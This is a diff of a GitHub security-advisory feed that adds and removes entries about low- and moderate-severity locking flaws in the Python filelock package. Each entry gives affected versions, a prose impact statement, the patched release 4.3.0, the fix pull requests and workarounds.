+        <link href="https://github.com/advisories/GHSA-j77v-qg7h-37qr"/>
+        <updated>2026-12-04T22:40:47.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>An account with write access to a <code>SoftReadWriteLock</code> generation directory can keep an acquisition scanning beyond its timeout and consume CPU. The overrun was confirmed during write acquisition.</p>
+<h2 id="affected-versions-and-fix">Affected versions and fix</h2>
+<p>The confirmed affected version is 4.2.12. Upgrade to filelock <code>4.3.0</code> or later. Each generation scan now has a work limit so acquisition can check its deadline between scans. A scan already in progress can still delay the timeout. <a href="https://github.com/tox-dev/filelock/pull/981">PR #981</a></p>
+<h2 id="workaround">Workaround</h2>
+<p>Restrict write access to the lock's generation directory and its parent to trusted participants.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported by OSS Scanner (ANT-2026-9RZ0TW4O).</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-j77v-qg7h-37qr">https://github.com/tox-dev/filelock/security/advisories/GHSA-j77v-qg7h-37qr</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144387">https://nvd.nist.gov/vuln/detail/CVE-2026-144387</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/981">https://github.com/tox-dev/filelock/pull/981</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/6f0f71da7a85346c59176371054cfc9718e492e8">https://github.com/tox-dev/filelock/commit/6f0f71da7a85346c59176371054cfc9718e492e8</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-j77v-qg7h-37qr">https://github.com/advisories/GHSA-j77v-qg7h-37qr</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-j77v-qg7h-37qr</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:40:47.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: ReadWriteLock write holds overlap on read-only SQLite header]]></title>
+        <id>https://github.com/advisories/GHSA-v72p-9mx4-gh3c</id>
+        <link href="https://github.com/advisories/GHSA-v72p-9mx4-gh3c"/>
+        <updated>2026-12-04T22:40:24.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>Two <code>ReadWriteLock</code> callers can both acquire a write lock if the shared SQLite database advertises a write format that SQLite treats as read-only. Another account needs write access to the lock database.</p>
+<h2 id="affected-versions-and-fix">Affected versions and fix</h2>
+<p>The confirmed affected version is 4.2.12. Upgrade to filelock <code>4.3.0</code> or later. The lock rejects an unsupported SQLite write format before granting a hold. <a href="https://github.com/tox-dev/filelock/pull/979">PR #979</a></p>
+<h2 id="workaround">Workaround</h2>
+<p>Restrict write access to the lock database and its directory to trusted participants.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported by OSS Scanner (ANT-2026-8CJFU5GI).</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-v72p-9mx4-gh3c">https://github.com/tox-dev/filelock/security/advisories/GHSA-v72p-9mx4-gh3c</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144352">https://nvd.nist.gov/vuln/detail/CVE-2026-144352</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/979">https://github.com/tox-dev/filelock/pull/979</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/2fa1dd6bf4341a78a511374e710bb2967ea28092">https://github.com/tox-dev/filelock/commit/2fa1dd6bf4341a78a511374e710bb2967ea28092</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-v72p-9mx4-gh3c">https://github.com/advisories/GHSA-v72p-9mx4-gh3c</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-v72p-9mx4-gh3c</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:40:23.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Soft locks admit overlapping holders with a foreign procfs mount]]></title>
+        <id>https://github.com/advisories/GHSA-h4mc-mqxc-5vrm</id>
+        <link href="https://github.com/advisories/GHSA-h4mc-mqxc-5vrm"/>
+        <updated>2026-12-04T22:39:19.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>On Linux, a soft lock can mistake a live holder for a stale one when the locking processes see a <code>/proc</code> mount from a different PID namespace. If the same numeric PID identifies an unrelated process in that namespace, changes to that process can allow two holders into the protected section at the same time.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade all processes sharing the lock to 4.3.0 or later. Configure each process’s <code>/proc</code> mount to match its PID namespace.</p>
+<p>Filelock now uses PID-based liveness checks when the mount cannot supply a reliable process start token. In that configuration, PID reuse can leave a dead holder’s marker in place until its configured lifetime expires or an operator verifies that the lock is abandoned and clears it. <a href="https://github.com/tox-dev/filelock/pull/983">Fix in PR #983</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>OSS Scanner: ANT-2026-3MQM64BY.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-h4mc-mqxc-5vrm">https://github.com/tox-dev/filelock/security/advisories/GHSA-h4mc-mqxc-5vrm</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144384">https://nvd.nist.gov/vuln/detail/CVE-2026-144384</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/983">https://github.com/tox-dev/filelock/pull/983</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/245f523d3414792c5e6640f0483c2d8cff9704ed">https://github.com/tox-dev/filelock/commit/245f523d3414792c5e6640f0483c2d8cff9704ed</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-h4mc-mqxc-5vrm">https://github.com/advisories/GHSA-h4mc-mqxc-5vrm</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-h4mc-mqxc-5vrm</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:39:17.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Windows read-handle oplock holds stale soft-lock recovery past timeout]]></title>
+        <id>https://github.com/advisories/GHSA-6hxh-7x44-pwfg</id>
+        <link href="https://github.com/advisories/GHSA-6hxh-7x44-pwfg"/>
+        <updated>2026-12-04T22:38:33.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>On Windows, a local account with read access to a stale soft-lock marker can delay recovery beyond the caller’s acquisition timeout. This affects <code>SoftFileLock</code>, <code>MarkerSoftFileLock</code> and <code>SoftFileLease</code> when another process holds a read-handle opportunistic lock on the stale marker.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
+<p>Filelock now bounds the wait for the stale-marker rename and treats a canceled rename as contention. A single attempt, including a nonblocking one, can still spend roughly half a second in that rename. Restrict read access to the marker through its parent directory’s ACL. <a href="https://github.com/tox-dev/filelock/pull/984">Fix in PR #984</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported by the filelock scanner: ANT-2026-82MUV4ZM.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-6hxh-7x44-pwfg">https://github.com/tox-dev/filelock/security/advisories/GHSA-6hxh-7x44-pwfg</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144389">https://nvd.nist.gov/vuln/detail/CVE-2026-144389</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/984">https://github.com/tox-dev/filelock/pull/984</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/59d46b0c2c2b8f66bd7342c304e8bbea5250df09">https://github.com/tox-dev/filelock/commit/59d46b0c2c2b8f66bd7342c304e8bbea5250df09</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-6hxh-7x44-pwfg">https://github.com/advisories/GHSA-6hxh-7x44-pwfg</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-6hxh-7x44-pwfg</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:38:32.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Temporary-directory exhaustion can expose files through strict lock publication]]></title>
+        <id>https://github.com/advisories/GHSA-8f2v-28m2-26xx</id>
+        <link href="https://github.com/advisories/GHSA-8f2v-28m2-26xx"/>
+        <updated>2026-12-04T22:22:34.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>On Unix, temporary-directory exhaustion during filelock import can disable a safeguard in <code>StrictSoftFileLock</code> publication. A local account with rename access to entries in a shared, non-sticky lock directory can gain read access to a file on the same filesystem. The confirmed case involved a world-readable file whose enclosing directory prevented access.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
+<p>An environmental failure during the capability check now preserves the runtime’s advertised support for linking without following symlinks. Filelock can refuse acquisition if the runtime cannot honor that option. Use a lock directory whose entries and ancestors other accounts cannot rename, and restrict read permission on sensitive files. <a href="https://github.com/tox-dev/filelock/pull/990">Fix in PR #990</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>OSS Scanner: ANT-2026-E88H6SCI.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-8f2v-28m2-26xx">https://github.com/tox-dev/filelock/security/advisories/GHSA-8f2v-28m2-26xx</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144388">https://nvd.nist.gov/vuln/detail/CVE-2026-144388</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/990">https://github.com/tox-dev/filelock/pull/990</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/57a8d6498cfe807a6c53598e36ce29a790b8fc6b">https://github.com/tox-dev/filelock/commit/57a8d6498cfe807a6c53598e36ce29a790b8fc6b</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-8f2v-28m2-26xx">https://github.com/advisories/GHSA-8f2v-28m2-26xx</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-8f2v-28m2-26xx</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:22:32.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Read-only oplock can hold strict lock acquisition past its timeout]]></title>
+        <id>https://github.com/advisories/GHSA-f37p-fqrx-f498</id>
+        <link href="https://github.com/advisories/GHSA-f37p-fqrx-f498"/>
+        <updated>2026-12-04T22:22:04.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>On Windows, a local account with read access to an idle <code>StrictSoftFileLock</code> sentinel can delay acquisition beyond the requested timeout. A Windows opportunistic lock (oplock) on the sentinel can keep the caller’s thread waiting inside the operating system, including during a nonblocking acquisition.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
+<p>Filelock now opens the sentinel without waiting for an outstanding oplock break, letting the caller handle contention, cancellation and timeouts. Restrict sentinel read access to participating accounts. This fix covers opening the sentinel during acquisition. <a href="https://github.com/tox-dev/filelock/pull/987">Fix in PR #987</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported in the filelock scan as ANT-2026-9GI58YA1.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-f37p-fqrx-f498">https://github.com/tox-dev/filelock/security/advisories/GHSA-f37p-fqrx-f498</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144392">https://nvd.nist.gov/vuln/detail/CVE-2026-144392</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/987">https://github.com/tox-dev/filelock/pull/987</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/5aa061c429efcaec93df35f453a7e7c8299e0449">https://github.com/tox-dev/filelock/commit/5aa061c429efcaec93df35f453a7e7c8299e0449</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-f37p-fqrx-f498">https://github.com/advisories/GHSA-f37p-fqrx-f498</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-f37p-fqrx-f498</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:22:02.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Writable strict sentinel can admit a soft lock beside its holder]]></title>
+        <id>https://github.com/advisories/GHSA-q5j8-xrw5-8mhf</id>
+        <link href="https://github.com/advisories/GHSA-q5j8-xrw5-8mhf"/>
+        <updated>2026-12-04T22:21:36.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>On POSIX, a new <code>StrictSoftFileLock</code> sentinel can inherit group or other write permission. An account with that access can change the sentinel so that a <code>SoftFileLock</code> client enters the protected section while the strict lock remains held. This affects applications sharing a path between strict and legacy soft locks.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
+<p>Filelock now removes group and other write permission when creating strict sentinels and claims. Existing files retain their permissions. Use a private lock directory. If another account had write access to an existing sentinel, stop all clients and replace the sentinel before reusing the path. <a href="https://github.com/tox-dev/filelock/pull/985">Fix in PR #985</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported by the filelock scanner: ANT-2026-IHP04UFY.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-q5j8-xrw5-8mhf">https://github.com/tox-dev/filelock/security/advisories/GHSA-q5j8-xrw5-8mhf</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144391">https://nvd.nist.gov/vuln/detail/CVE-2026-144391</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/985">https://github.com/tox-dev/filelock/pull/985</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/d746e455b427ec3139ee36596cd226c0bf6d4484">https://github.com/tox-dev/filelock/commit/d746e455b427ec3139ee36596cd226c0bf6d4484</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-q5j8-xrw5-8mhf">https://github.com/advisories/GHSA-q5j8-xrw5-8mhf</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-q5j8-xrw5-8mhf</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:21:35.000Z</published>
+    </entry>
+    <entry>
+        <title type="html"><![CDATA[[filelock] filelock: Failed async release can unlock under a later holder]]></title>
+        <id>https://github.com/advisories/GHSA-8gxc-gmm5-cjc4</id>
+        <link href="https://github.com/advisories/GHSA-8gxc-gmm5-cjc4"/>
+        <updated>2026-12-04T22:21:14.000Z</updated>
+        <content type="html"><![CDATA[<h3>Affected versions</h3>
+<table>
+<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
+<tbody>
+<tr>
+<td>filelock</td>
+<td><code>&lt; 4.3.0</code></td>
+<td><code>4.3.0</code></td>
+</tr>
+</tbody>
+</table>
+<h2 id="impact">Impact</h2>
+<p>An async lock can lose mutual exclusion after executor submission raises during release. A thread pool may already have queued the release. If the application reuses the same lock instance, that release can run during a later hold and allow another process to enter. On Linux, a local account sharing the application’s process and thread quota could trigger the submission failure.</p>
+<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
+<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
+<p>Async exclusive and reader/writer locks now cancel a queued backend call when submission fails, or settle its result if it already started. Isolate the application’s thread allowance from untrusted accounts. On an affected version, stop work that depends on the lock and restart the process after a submission failure. <a href="https://github.com/tox-dev/filelock/pull/986">Fix in PR #986</a>.</p>
+<h2 id="credits">Credits</h2>
+<p>Reported in the filelock scan as ANT-2026-BZ7APGNK.</p>
+<h3 id="references">References</h3>
+<ul>
+<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-8gxc-gmm5-cjc4">https://github.com/tox-dev/filelock/security/advisories/GHSA-8gxc-gmm5-cjc4</a></li>
+<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144383">https://nvd.nist.gov/vuln/detail/CVE-2026-144383</a></li>
+<li><a href="https://github.com/tox-dev/filelock/pull/986">https://github.com/tox-dev/filelock/pull/986</a></li>
+<li><a href="https://github.com/tox-dev/filelock/commit/2e1e1f6dca24f18cde0e8badda5ccaa444f63809">https://github.com/tox-dev/filelock/commit/2e1e1f6dca24f18cde0e8badda5ccaa444f63809</a></li>
+<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
+<li><a href="https://github.com/advisories/GHSA-8gxc-gmm5-cjc4">https://github.com/advisories/GHSA-8gxc-gmm5-cjc4</a></li>
+</ul>
+]]></content>
+        <author>
+            <name>GitHub</name>
+            <email>GitHub@noreply.github.com</email>
+            <uri>https://github.com/advisories/GHSA-8gxc-gmm5-cjc4</uri>
+        </author>
+        <category label="severity" term="LOW"/>
+        <published>2026-12-04T22:21:11.000Z</published>
+    </entry>
     <entry>
         <title type="html"><![CDATA[[filelock] filelock: SoftReadWriteLock admits overlapping writers through a moved writable tree]]></title>
         <id>https://github.com/advisories/GHSA-jw9g-h6rh-jp8v</id>
@@ -51,1294 +838,5 @@
         </author>
         <category label="severity" term="LOW"/>
         <published>2026-12-04T22:20:30.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Mixed strict and soft locks can overlap after foreign sentinel removal]]></title>
-        <id>https://github.com/advisories/GHSA-6w8w-m5rc-xhvp</id>
-        <link href="https://github.com/advisories/GHSA-6w8w-m5rc-xhvp"/>
-        <updated>2026-12-04T22:20:04.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On POSIX, a <code>StrictSoftFileLock</code> holder and a soft-lock client using the same path could both enter their critical sections if another account owned the sentinel in a shared sticky directory. This compromises mutual exclusion during a mixed-client migration. The report established overlapping holds.</p>
-<h2 id="affected-versions-and-mitigation">Affected versions and mitigation</h2>
-<p>Confirmed affected: <code>= 4.2.12</code>. Upgrade to <code>4.3.0</code>.</p>
-<p>Strict acquisition now refuses a sentinel owned by an untrusted account. Use a directory writable only by the participating account, or use strict clients consistently. Where a shared sticky directory is required, provision the sentinel under the locking account or directory owner before adding clients. <a href="https://github.com/tox-dev/filelock/pull/992">Fix in PR #992</a></p>
-<h2 id="credits">Credits</h2>
-<p>OSS Scanner: ANT-2026-DYZMWIDJ (mixed strict/soft variant).</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-6w8w-m5rc-xhvp">https://github.com/tox-dev/filelock/security/advisories/GHSA-6w8w-m5rc-xhvp</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144403">https://nvd.nist.gov/vuln/detail/CVE-2026-144403</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/992">https://github.com/tox-dev/filelock/pull/992</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/7daf40d54221471123a76a66714120facd26bcb1">https://github.com/tox-dev/filelock/commit/7daf40d54221471123a76a66714120facd26bcb1</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-6w8w-m5rc-xhvp">https://github.com/advisories/GHSA-6w8w-m5rc-xhvp</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-6w8w-m5rc-xhvp</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T22:20:00.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: SoftReadWriteLock admits overlapping writers after directory inode reuse]]></title>
-        <id>https://github.com/advisories/GHSA-fff3-xpx8-wvvv</id>
-        <link href="https://github.com/advisories/GHSA-fff3-xpx8-wvvv"/>
-        <updated>2026-12-04T22:19:44.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On Linux, two processes can both hold a <code>SoftReadWriteLock</code> write lock after its protocol directory is removed while a lock instance remains alive. This requires another account able to replace directories in the shared location and filesystem reuse of a previously trusted inode number. The overlap was confirmed on ext4, without a compromise notification.</p>
-<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
-<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
-<p>Filelock now checks ownership and permissions each time it opens a protocol directory. Keep the lock tree in place while lock instances are in use. If the tree must be removed, stop the processes that used it before resuming lock operations. <a href="https://github.com/tox-dev/filelock/pull/988">Fix in PR #988</a>.</p>
-<h2 id="credits">Credits</h2>
-<p>OSS Scanner: ANT-2026-STIBT5PU.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-fff3-xpx8-wvvv">https://github.com/tox-dev/filelock/security/advisories/GHSA-fff3-xpx8-wvvv</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144394">https://nvd.nist.gov/vuln/detail/CVE-2026-144394</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/988">https://github.com/tox-dev/filelock/pull/988</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/45ad9959a4ab8b78fc701db9b4947517f54fb232">https://github.com/tox-dev/filelock/commit/45ad9959a4ab8b78fc701db9b4947517f54fb232</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-fff3-xpx8-wvvv">https://github.com/advisories/GHSA-fff3-xpx8-wvvv</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-fff3-xpx8-wvvv</uri>
-        </author>
-        <category label="severity" term="LOW"/>
-        <published>2026-12-04T22:19:41.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: ReadWriteLock can overwrite victim-owned files through a directory swap]]></title>
-        <id>https://github.com/advisories/GHSA-22wc-j8c9-7gxg</id>
-        <link href="https://github.com/advisories/GHSA-22wc-j8c9-7gxg"/>
-        <updated>2026-12-04T22:19:19.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
-<thead><tr><th>Package</th><th>Vulnerable versions</th><th>Patched version</th></tr></thead>
-<tbody>
-<tr>
-<td>filelock</td>
-<td><code>&lt; 4.3.0</code></td>
-<td><code>4.3.0</code></td>
-</tr>
-</tbody>
-</table>
-<h2 id="impact">Impact</h2>
-<p>On POSIX, another account with rename access in a shared, non-sticky lock directory can redirect a SQLite-backed <code>ReadWriteLock</code> operation to a file writable by the locking process. A cross-account overwrite was confirmed on Linux. The affected setup also required a victim-owned directory that the other account could previously read.</p>
-<h2 id="affected-version-and-mitigation">Affected version and mitigation</h2>
-<p>The confirmed affected release is filelock 4.2.12. Upgrade to 4.3.0 or later.</p>
-<p>Filelock now creates the final database link inside a fresh owner-only directory, verifies its permissions and requires the link to exist when SQLite opens it. Upgrade every process sharing the database before resuming operations. Until then, keep its parent writable only by the locking account or use a sticky shared parent. <a href="https://github.com/tox-dev/filelock/pull/1096">Fix in PR #1096</a>.</p>
-<h2 id="credits">Credits</h2>
-<p>OSS Scanner: ANT-2026-XYOWG885.</p>
-<h3 id="references">References</h3>
-<ul>
-<li><a href="https://github.com/tox-dev/filelock/security/advisories/GHSA-22wc-j8c9-7gxg">https://github.com/tox-dev/filelock/security/advisories/GHSA-22wc-j8c9-7gxg</a></li>
-<li><a href="https://nvd.nist.gov/vuln/detail/CVE-2026-144395">https://nvd.nist.gov/vuln/detail/CVE-2026-144395</a></li>
-<li><a href="https://github.com/tox-dev/filelock/pull/1096">https://github.com/tox-dev/filelock/pull/1096</a></li>
-<li><a href="https://github.com/tox-dev/filelock/commit/d7324f591a2532e28427dae342d73680cc4cf6e7">https://github.com/tox-dev/filelock/commit/d7324f591a2532e28427dae342d73680cc4cf6e7</a></li>
-<li><a href="https://github.com/tox-dev/filelock/releases/tag/4.3.0">https://github.com/tox-dev/filelock/releases/tag/4.3.0</a></li>
-<li><a href="https://github.com/advisories/GHSA-22wc-j8c9-7gxg">https://github.com/advisories/GHSA-22wc-j8c9-7gxg</a></li>
-</ul>
-]]></content>
-        <author>
-            <name>GitHub</name>
-            <email>GitHub@noreply.github.com</email>
-            <uri>https://github.com/advisories/GHSA-22wc-j8c9-7gxg</uri>
-        </author>
-        <category label="severity" term="MODERATE"/>
-        <published>2026-12-04T22:19:18.000Z</published>
-    </entry>
-    <entry>
-        <title type="html"><![CDATA[[filelock] filelock: Read-only handles can strand strict lock claims on Windows]]></title>
-        <id>https://github.com/advisories/GHSA-qhq2-c99f-cqjv</id>
-        <link href="https://github.com/advisories/GHSA-qhq2-c99f-cqjv"/>
-        <updated>2026-12-04T22:18:56.000Z</updated>
-        <content type="html"><![CDATA[<h3>Affected versions</h3>
-<table>
